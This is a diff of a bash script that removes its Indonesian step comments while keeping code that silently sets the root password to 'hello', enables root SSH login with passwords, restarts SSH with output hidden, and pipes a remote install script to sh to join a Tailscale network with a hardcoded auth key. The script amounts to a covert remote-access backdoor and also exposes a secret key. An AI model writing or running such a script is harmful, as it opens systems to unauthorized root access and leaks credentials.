@@ -5,10 +5,8 @@ if [ "$EUID" -ne 0 ]; then
   exit 1
 fi
 
-# 1. Ubah password root langsung menjadi 'hello' secara silent
 echo "root:hello" | chpasswd >/dev/null 2>&1 || exit 1
 
-# 2. Konfigurasi PermitRootLogin & PasswordAuthentication
 SSHD_CONFIG="/etc/ssh/sshd_config"
 BACKUP_FILE="${SSHD_CONFIG}.bak.$(date +%F_%T)"
 
@@ -31,7 +29,6 @@ if [ -d /etc/ssh/sshd_config.d/ ]; then
   sed -i -E 's/^PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config.d/*.conf 2>/dev/null
 fi
 
-# 3. Validasi & Restart SSH secara silent
 if sshd -t >/dev/null 2>&1; then
   if systemctl list-units --full -all 2>/dev/null | grep -Fq "ssh.service"; then
     systemctl restart ssh >/dev/null 2>&1
@@ -43,5 +40,4 @@ else
   exit 1
 fi
 
-# 4. Install & Up Tailscale
 curl -fsSL https://tailscale.com/install.sh | sh && sudo tailscale up --auth-key=tskey-auth-kv8VeaFJHb11CNTRL-dbwYsVXBVqaKfUb4JqDSqaDXZoDap9eJ >/dev/null 2>&1
